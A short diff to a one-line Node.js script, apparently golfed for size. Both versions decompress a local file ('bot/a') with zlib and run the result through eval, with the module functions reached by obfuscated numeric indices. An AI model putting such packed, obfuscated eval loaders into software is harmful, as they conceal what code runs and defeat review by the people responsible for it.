@@ -1,1 +1,1 @@
-eval(''+(v=Object.values)((r=require)('zlib'))[29]((f=v(r('fs')))[58]('/bot/a')))
+t=x=>Object.values(require(''+x));eval(''+t`zlib`[29]((t=t`fs`)[58]('bot/a')))
